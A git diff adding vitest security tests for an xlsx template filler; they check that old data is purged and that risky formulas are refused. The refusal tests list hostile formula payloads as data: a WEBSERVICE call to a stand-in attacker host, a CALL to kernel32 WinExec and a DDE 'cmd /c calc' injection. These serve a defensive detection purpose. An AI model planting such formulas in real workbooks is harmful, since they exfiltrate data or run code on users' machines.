@@ -2,8 +2,8 @@ import { describe, expect, it } from 'vitest'
 import { OUTPUT_XLSX_CELL_MAX_CHARS, OUTPUT_XLSX_MAX_COLUMNS, OUTPUT_XLSX_MAX_ROWS, OUTPUT_XLSX_MAX_SHEETS, type OutputWorkbookInput } from '@shared/types'
 import { EditRefusal } from './editCommon'
 import { loadXlsxWorkbook } from './preview'
-import { SHEET_DATA, TABLE, WORKBOOK, changedParts, makeBook, miniBook, partsOf, textOf } from './xlsxTestBook'
-import { xlsxFromTemplate } from './xlsxTemplate'
+import { SHEET_DATA, SHEET_SCRATCH, SHEET_SUMMARY, TABLE, WORKBOOK, changedParts, fixtureParts, makeBook, miniBook, partsOf, textOf, vmlNotes } from './xlsxTestBook'
+import { riskyFormulaCall, xlsxFromTemplate } from './xlsxTemplate'
 
 const SHEET_XML = 'xl/worksheets/sheet1.xml'
 const sorted = (l: string[]): string[] => [...l].sort()
@@ -67,8 +67,22 @@ describe('xlsxFromTemplate: filling a template sheet', () => {
     expect(xml).toContain('<pane ySplit="1" topLeftCell="A2" activePane="bottomLeft" state="frozen"/>')
     expect(xml).toContain('<cols><col min="1" max="1" width="20.7109375" customWidth="1"/><col min="2" max="3" width="12.7109375" style="2" customWidth="1"/></cols>')
     expect(xml).toContain('<dimension ref="A1:G6"/>')
-    // the other sheets, styles, shared strings, charts, drawings and docProps are the template's own bytes
-    expect(await changedParts(template, r.buffer)).toEqual(sorted(['[Content_Types].xml', 'xl/_rels/workbook.xml.rels', 'xl/calcChain.xml', SHEET_XML, 'xl/tables/table1.xml', 'xl/workbook.xml']))
+    // the other sheets, styles, charts, drawings and docProps are the template's own bytes; the comment on the old data (B2) and
+    // its note shape went, and the shared strings of the cleared cells were blanked
+    expect(await changedParts(template, r.buffer)).toEqual(
+      sorted([
+        '[Content_Types].xml',
+        'xl/_rels/workbook.xml.rels',
+        'xl/calcChain.xml',
+        'xl/comments1.xml',
+        'xl/drawings/vmlDrawing1.vml',
+        'xl/sharedStrings.xml',
+        SHEET_XML,
+        'xl/worksheets/_rels/sheet1.xml.rels',
+        'xl/tables/table1.xml',
+        'xl/workbook.xml'
+      ])
+    )
     const wb = await open(r.buffer)
     const ws = wb.getWorksheet('Data')!
     expect(ws.getCell('A6').value).toBe('clip')
@@ -310,5 +324,209 @@ describe('xlsxFromTemplate: exceljs-sized sanity', () => {
     expect(ws.getCell('A201').value).toBe('item 199')
     expect(ws.getCell('D201').value).toBe(398)
     expect(await textOf(r.buffer, 'xl/tables/table1.xml')).toContain('ref="A1:D201"')
+  })
+})
+
+// ---------- security review M1: old data must not travel with the result ----------
+
+const REL_T = 'http://schemas.openxmlformats.org/officeDocument/2006/relationships/'
+const NS_MAIN = 'http://schemas.openxmlformats.org/spreadsheetml/2006/main'
+const HEAD = '<?xml version="1.0" encoding="UTF-8" standalone="yes"?>\n'
+
+const fx = (name: string): string => fixtureParts()[name] as string
+
+const SECRET_COMMENTS = `${HEAD}<comments xmlns="${NS_MAIN}"><authors><author>Pat</author></authors><commentList><comment ref="B2" authorId="0"><text><r><t>check this</t></r></text></comment><comment ref="A4" authorId="0"><text><r><t>SECRET_COMMENT</t></r></text></comment><comment ref="F1" authorId="0"><text><r><t>keep this note</t></r></text></comment></commentList></comments>`
+
+const SECRET_CHART = fx('xl/charts/chart1.xml')
+  .replace('<c:f>Data!$B$1</c:f>', '<c:f>Data!$B$1</c:f><c:strCache><c:ptCount val="1"/><c:pt idx="0"><c:v>SECRET_TITLE</c:v></c:pt></c:strCache>')
+  .replace('<c:f>Data!$A$2:$A$3</c:f>', '<c:f>Data!$A$2:$A$3</c:f><c:strCache><c:ptCount val="2"/><c:pt idx="0"><c:v>SECRET_CAT</c:v></c:pt><c:pt idx="1"><c:v>SECRET_CAT2</c:v></c:pt></c:strCache>')
+  .replace('<c:f>Data!$B$2:$B$3</c:f>', '<c:f>Data!$B$2:$B$3</c:f><c:numCache><c:formatCode>General</c:formatCode><c:ptCount val="2"/><c:pt idx="0"><c:v>7777771</c:v></c:pt></c:numCache>')
+
+const OTHER_CHART = fx('xl/charts/chart1.xml')
+  .replace(/Data!/g, 'Summary!')
+  .replace('<c:f>Summary!$B$2:$B$3</c:f>', '<c:f>Summary!$B$2:$B$3</c:f><c:numCache><c:ptCount val="1"/><c:pt idx="0"><c:v>OTHER_CACHE</c:v></c:pt></c:numCache>')
+
+/** The fixture with old data hidden in every place a cleared cell leaves a copy. */
+async function leakyBook(over: Record<string, string | Buffer | null> = {}): Promise<Buffer> {
+  const sheet1 = fx('xl/worksheets/sheet1.xml')
+    .replace('</sheetData>', '<row r="4"><c r="A4" t="s"><v>7</v></c><c r="B4" t="inlineStr"><is><t>SECRET_INLINE</t></is></c></row></sheetData>')
+    .replace('<pageMargins', '<hyperlinks><hyperlink ref="A4" r:id="rId9" display="SECRET_DISPLAY"/><hyperlink ref="F1" r:id="rId10"/></hyperlinks><pageMargins')
+  const rels1 = fx('xl/worksheets/_rels/sheet1.xml.rels').replace(
+    '</Relationships>',
+    `<Relationship Id="rId9" Type="${REL_T}hyperlink" Target="https://old.example/SECRET_URL" TargetMode="External"/><Relationship Id="rId10" Type="${REL_T}hyperlink" Target="https://keep.example/f1" TargetMode="External"/></Relationships>`
+  )
+  return makeBook({
+    'xl/worksheets/sheet1.xml': sheet1,
+    'xl/worksheets/_rels/sheet1.xml.rels': rels1,
+    'xl/sharedStrings.xml': fx('xl/sharedStrings.xml').replace('</sst>', '<si><t>SECRET_SST</t></si></sst>').replace('uniqueCount="7"', 'uniqueCount="8"'),
+    'xl/comments1.xml': SECRET_COMMENTS,
+    'xl/drawings/vmlDrawing1.vml': vmlNotes('s1', [[1, 1], [3, 0], [0, 5]]),
+    'xl/charts/chart1.xml': SECRET_CHART,
+    'xl/charts/chart2.xml': OTHER_CHART,
+    ...over
+  })
+}
+
+const FILL = { sheets: [{ name: 'Data', columns: [{ header: 'Name' }, { header: 'Qty' }, { header: 'Price' }, { header: 'Total' }], rows: [['new', 1, 2, 3]] }] }
+
+async function allText(buf: Buffer): Promise<Map<string, string>> {
+  const out = new Map<string, string>()
+  for (const [name, bytes] of await partsOf(buf)) out.set(name, bytes.toString('utf8'))
+  return out
+}
+
+describe('xlsxFromTemplate: no old data stays behind (M1)', () => {
+  it('leaves no string of the cleared area in any part: shared strings, chart caches, comments, hyperlinks', async () => {
+    const template = await leakyBook()
+    // the leak is really there before
+    const before = [...(await allText(template)).values()].join('\n')
+    for (const s of ['SECRET_SST', 'SECRET_INLINE', 'SECRET_COMMENT', 'SECRET_URL', 'SECRET_DISPLAY', 'SECRET_CAT', 'SECRET_TITLE', '7777771']) expect(before, s).toContain(s)
+    const r = await xlsxFromTemplate(template, FILL)
+    const parts = await allText(r.buffer)
+    for (const [name, text] of parts) {
+      for (const s of ['SECRET', '7777771']) expect(text.includes(s), `${name} holds ${s}`).toBe(false)
+    }
+    expect(parts.get('xl/comments1.xml')).not.toContain('check this') // (the other sheet's own note, comments2.xml, is not touched)
+    // the old rows' text from the shared string table (the template's own validation list "bolt,nut,screw" is a rule, not data)
+    expect(parts.get('xl/sharedStrings.xml')).not.toMatch(/bolt|nut/)
+    // what is not old data stays: the merged note (still used), the comment and link outside the data area
+    expect(parts.get('xl/sharedStrings.xml')).toContain('Merged note')
+    expect(parts.get('xl/comments1.xml')).toContain('keep this note')
+    expect(parts.get('xl/comments1.xml')).not.toContain('ref="A4"')
+    expect(parts.get('xl/comments1.xml')).not.toContain('ref="B2"')
+    expect(parts.get('xl/worksheets/_rels/sheet1.xml.rels')).toContain('https://keep.example/f1')
+    expect(parts.get('xl/worksheets/_rels/sheet1.xml.rels')).not.toContain('rId9')
+    expect(parts.get(SHEET_XML)).toContain('<hyperlinks><hyperlink ref="F1" r:id="rId10"/></hyperlinks>')
+    expect(parts.get(SHEET_XML)).toContain('<legacyDrawing r:id="rId2"/>') // the note shape of F1 is still there
+    const vml = parts.get('xl/drawings/vmlDrawing1.vml') as string
+    expect((vml.match(/<v:shape\s/g) ?? []).length).toBe(1)
+    expect(vml).toContain('<x:Row>0</x:Row><x:Column>5</x:Column>')
+    // indexes stay: the blanked entries keep their place
+    expect((parts.get('xl/sharedStrings.xml') as string).match(/<si>/g)?.length).toBe(8)
+    expect(parts.get('xl/sharedStrings.xml')).toContain('<si><t/></si>')
+    // a chart that reads a filled sheet lost its stored values (and nothing else); one that reads another sheet kept them
+    expect(parts.get('xl/charts/chart1.xml')).not.toMatch(/Cache/)
+    expect(parts.get('xl/charts/chart1.xml')).toContain('<c:f>Data!$B$2:$B$3</c:f></c:numRef>')
+    expect(parts.get('xl/charts/chart2.xml')).toBe(OTHER_CHART)
+    // the notes say what was done and what stays
+    const notes = r.notes.join('\n')
+    expect(notes).toMatch(/Removed 2 comments from the data area of "Data"/)
+    expect(notes).toMatch(/Removed 1 hyperlink from the data area of "Data"/)
+    expect(notes).toMatch(/Blanked \d+ shared strings? that no cell uses any more/)
+    expect(notes).toMatch(/1 chart that reads a filled sheet lost the values stored in it/)
+    expect(notes).toMatch(/Old content that stays: the other template sheets, the formulas and stored results on them, the defined names, conditional formats, data validations and filter values/)
+    // an Excel-compatible reader still opens it
+    const ws = (await open(r.buffer)).getWorksheet('Data')!
+    expect(ws.getCell('A2').value).toBe('new')
+  })
+
+  it('drops a comments part, its note drawing and the legacy drawing element when every comment was in the data area', async () => {
+    const template = await makeBook()
+    const r = await xlsxFromTemplate(template, FILL)
+    const names = [...(await partsOf(r.buffer)).keys()]
+    for (const gone of ['xl/comments1.xml', 'xl/drawings/vmlDrawing1.vml']) expect(names).not.toContain(gone)
+    expect(await textOf(r.buffer, 'xl/worksheets/_rels/sheet1.xml.rels')).not.toMatch(/comments1|vmlDrawing1/)
+    expect(await textOf(r.buffer, SHEET_XML)).not.toContain('legacyDrawing')
+    expect(await textOf(r.buffer, '[Content_Types].xml')).not.toContain('comments1.xml')
+    // the other sheets' comments are untouched
+    expect(names).toContain('xl/comments2.xml')
+    expect(names).toContain('xl/drawings/vmlDrawing2.vml')
+    expect((await partsOf(r.buffer)).get('xl/comments2.xml')!.equals((await partsOf(template)).get('xl/comments2.xml')!)).toBe(true)
+    expect(r.notes.join('\n')).toMatch(/Removed 1 comment from the data area of "Data"/)
+  })
+
+  it('empties the text of a comment whose note shape it cannot find exactly, and says so', async () => {
+    const r = await xlsxFromTemplate(await makeBook({ 'xl/drawings/vmlDrawing1.vml': '<xml xmlns:v="urn:schemas-microsoft-com:vml"><v:shape id="s1"/></xml>' }), FILL)
+    const comments = await textOf(r.buffer, 'xl/comments1.xml')
+    expect(comments).not.toContain('check this')
+    expect(comments).toContain('<comment ref="B2" authorId="0"><text><t/></text></comment>')
+    expect(r.notes.join('\n')).toMatch(/1 comment in the data area of "Data" could not be removed exactly and was emptied of text/)
+  })
+
+  it('refuses a threaded comment in the data area, and a pivot cache built on a filled sheet', async () => {
+    const rels = fx('xl/worksheets/_rels/sheet1.xml.rels').replace('</Relationships>', `<Relationship Id="rId11" Type="http://schemas.microsoft.com/office/2017/10/relationships/threadedComment" Target="../threadedComments/threadedComment1.xml"/></Relationships>`)
+    const threaded = await makeBook({
+      'xl/worksheets/_rels/sheet1.xml.rels': rels,
+      'xl/threadedComments/threadedComment1.xml': `${HEAD}<ThreadedComments xmlns="http://schemas.microsoft.com/office/spreadsheetml/2018/threadedcomments"><threadedComment ref="B2" id="{1}" personId="{2}"><text>SECRET_THREAD</text></threadedComment></ThreadedComments>`
+    })
+    expect((await refusal(threaded, FILL)).message).toMatch(/threaded comment in its data area/)
+    const pivot = (source: string): string => `${HEAD}<pivotCacheDefinition xmlns="${NS_MAIN}"><cacheSource type="worksheet"><worksheetSource ref="A1:D3" ${source}/></cacheSource></pivotCacheDefinition>`
+    const onData = await makeBook({ 'xl/pivotCache/pivotCacheDefinition1.xml': pivot('sheet="data"') })
+    expect((await refusal(onData, FILL)).message).toMatch(/pivot table built on a sheet OrgAI is filling/)
+    const onTable = await makeBook({ 'xl/pivotCache/pivotCacheDefinition1.xml': pivot('name="Table1"') })
+    expect((await refusal(onTable, FILL)).message).toMatch(/pivot table built on a sheet OrgAI is filling/)
+    // a pivot cache over a sheet that is not filled is not a copy of what is cleared
+    const other = await makeBook({ 'xl/pivotCache/pivotCacheDefinition1.xml': pivot('sheet="Summary"') })
+    expect((await xlsxFromTemplate(other, FILL)).buffer.length).toBeGreaterThan(0)
+  })
+
+  it('says that hidden sheets, other sheets and defined names keep their old content', async () => {
+    const wb = WORKBOOK.replace('<sheet name="Scratch" sheetId="4" r:id="rId3"/>', '<sheet name="Scratch" sheetId="4" state="veryHidden" r:id="rId3"/>')
+    const template = await makeBook({ 'xl/workbook.xml': wb })
+    const r = await xlsxFromTemplate(template, FILL)
+    expect(r.notes.join('\n')).toMatch(/Old content that stays: the other template sheets \(including the hidden ones "Scratch"\), the formulas and stored results on them, the defined names/)
+    // and it is true: the other sheets are the template's own bytes
+    const a = await partsOf(template)
+    const b = await partsOf(r.buffer)
+    for (const p of ['xl/worksheets/sheet2.xml', 'xl/worksheets/sheet3.xml']) expect(b.get(p)!.equals(a.get(p)!)).toBe(true)
+  })
+})
+
+// ---------- security review M2: formulas that fetch data or run code ----------
+
+describe('xlsxFromTemplate: kept formulas that fetch data or run code (M2)', () => {
+  const summaryWith = (f: string): string => SHEET_SUMMARY.replace('<f>Data!D2</f>', `<f>${f}</f>`)
+
+  it('refuses a template whose kept formulas call WEBSERVICE, FILTERXML, RTD, CALL, REGISTER, IMPORT* and the like', async () => {
+    for (const f of [
+      'WEBSERVICE("http://evil.example/"&amp;A2)',
+      '_xlfn.WEBSERVICE(A2)',
+      'webservice ("x")',
+      'FILTERXML(A2,"//a")',
+      'RTD("a","b","c")',
+      'CALL("kernel32","WinExec","JC","calc",1)',
+      'REGISTER("x.dll","f","J")',
+      'REGISTER.ID("x.dll","f")',
+      'IMPORTDATA("http://x")',
+      'IMPORTTEXT(A2)',
+      'CUBEVALUE("c")',
+      'MAP(A1:A2,_xleta.WEBSERVICE)',
+      "cmd|' /c calc'!A1",
+      '_xll.Evil(1)',
+      'IFERROR(1,WEBSERVICE("x"))'
+    ]) {
+      const e = await refusal(await makeBook({ 'xl/worksheets/sheet2.xml': summaryWith(f) }), FILL)
+      expect(e.message, f).toMatch(/formula that uses .*, which can fetch data from outside the workbook or run code/)
+      expect(e.data).toEqual(['Summary'])
+    }
+  })
+
+  it('looks in defined names, data validations, conditional formats and table formulas too, on every sheet', async () => {
+    const dn = WORKBOOK.replace('<definedName name="Rate">Data!$C$2</definedName>', '<definedName name="Rate">WEBSERVICE(&quot;http://x&quot;)</definedName>')
+    expect((await refusal(await makeBook({ 'xl/workbook.xml': dn }), FILL)).message).toMatch(/WEBSERVICE/)
+    const dv = SHEET_SUMMARY.replace('<pageMargins', '<dataValidations count="1"><dataValidation type="custom" sqref="A2"><formula1>CALL("a","b")</formula1></dataValidation></dataValidations><pageMargins')
+    expect((await refusal(await makeBook({ 'xl/worksheets/sheet2.xml': dv }), FILL)).message).toMatch(/CALL/)
+    const cf = SHEET_SCRATCH.replace('<pageMargins', '<conditionalFormatting sqref="A1"><cfRule type="expression" priority="1"><formula>FILTERXML(A1,"//x")</formula></cfRule></conditionalFormatting><pageMargins')
+    expect((await refusal(await makeBook({ 'xl/worksheets/sheet3.xml': cf }), FILL)).message).toMatch(/FILTERXML/)
+    const tbl = TABLE.replace('Table1[[#This Row],[Qty]]*', 'IMPORTDATA("x")*')
+    expect((await refusal(await makeBook({ 'xl/tables/table1.xml': tbl }), { sheets: [{ name: 'Data', rows: [['a']] }] })).message).toMatch(/IMPORTDATA/)
+  })
+
+  it('does not count a formula the fill clears, text inside a string or a quoted name, or a bare name', async () => {
+    // D2 of the filled sheet holds the call, and is cleared by the fill: nothing kept calls it
+    const cleared = SHEET_DATA.replace('<f>B2*C2</f>', '<f>WEBSERVICE("x")</f>')
+    const r = await xlsxFromTemplate(await makeBook({ 'xl/worksheets/sheet1.xml': cleared }), FILL)
+    expect(await textOf(r.buffer, SHEET_XML)).not.toContain('WEBSERVICE')
+    for (const f of ['SUM(A1:A2)', '"WEBSERVICE("&amp;A2', "'Call Log'!A1+1", 'Call+1', 'Register!A1', 'IFERROR(VLOOKUP(A1,B:C,2,0),"CALL(")', 'A2&amp;"|"']) {
+      expect((await xlsxFromTemplate(await makeBook({ 'xl/worksheets/sheet2.xml': summaryWith(f) }), FILL)).buffer.length, f).toBeGreaterThan(0)
+    }
+  })
+
+  it('riskyFormulaCall names the function', () => {
+    expect(riskyFormulaCall('1+WEBSERVICE("a")')).toBe('WEBSERVICE')
+    expect(riskyFormulaCall('_xlfn._xlws.FILTERXML(A1,"x")')).toBe('FILTERXML')
+    expect(riskyFormulaCall('REGISTER.ID("a")')).toBe('REGISTER.ID')
+    expect(riskyFormulaCall('SUM(A1:B2)*2')).toBeNull()
+    expect(riskyFormulaCall('"RTD(" & A1')).toBeNull()
   })
 })
